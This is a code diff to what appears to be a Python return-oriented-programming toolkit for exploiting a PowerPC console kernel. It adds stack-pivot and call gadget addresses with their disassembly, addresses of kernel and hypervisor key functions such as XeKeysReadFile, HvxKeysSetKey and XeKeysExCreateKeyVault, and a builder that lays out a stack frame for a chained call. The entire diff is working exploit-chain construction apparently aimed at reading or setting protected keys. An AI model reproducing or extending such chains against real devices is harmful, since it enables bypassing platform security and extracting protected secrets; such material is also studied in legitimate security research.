@@ -65,6 +65,28 @@ GADGETS = {
     # mtlr      r12
     # blr
     "pivot": 0x80078D90,
+    # addi      r1, r31, 0x70
+    # lwz       r12, var_8(r1)
+    # mtlr      r12
+    # ld        r30, var_18(r1)
+    # ld        r31, var_10(r1)
+    # blr
+    "pivot_r31": 0x80071658,
+    # lwz       r11, 0x50(r1)
+    # rlwinm    r3, r11, 0xe, 0x1f, 0x1f
+    # addi      r1, r1, 0x60
+    # lwz       r12, var_8(r1)
+    # mtlr      r12
+    # blr
+    "load_r11": 0x80069788,
+    # lwz       r11, 0x58(r1)
+    # lwz       r3, 0x50(r1)
+    # mtctr     r11
+    # bctrl
+    # mr        r3, r31
+    # addi      r1, r1, 0x90
+    # b         __restgprlr_28
+    "call_stack_rest28": 0x8007C238,
     # lwz       r11, 0x100(r13)
     # lbz       r3, 0x73(r11)
     # blr
@@ -83,8 +105,11 @@ FUNCS = {
     "MmAllocatePhysicalMemoryEx": 0x800801D8,
     "DbgBreakPoint": 0x80085EA0,
     "XeKeysReadFile": 0x8010A1B0,
+    "XeKeysExCreateKeyVault": 0x8010A598,
+    "HvxKeysSetKey": 0x80108480,
     "KeSetAffinityThread": 0x80070378,
     "KeSuspendThread": 0x80070CE0,
+    "MmMapPCISpace": 0x8007FFF8,
 }
 
 
@@ -156,6 +181,24 @@ def g_mr_r3_r31(b, r31, saved_lr):
 def g_cf_dispatch(b, r31, saved_lr):
     b.fill(0x50)
     b.add(r31 >> 32, r31, saved_lr, 0)
+
+
+def g_call_stack_rest28(b, r3, func, r29, r30, r31, saved_lr):
+    b.fill(0x50)
+    b.add(r3, 0, func, 0)
+    b.fill(8)
+    b.add(
+        0,
+        0,  # r28
+        r29 >> 32,
+        r29,
+        r30 >> 32,
+        r30,
+        r31 >> 32,
+        r31,
+        saved_lr,
+        0,
+    )
 
 
 # Macro builders
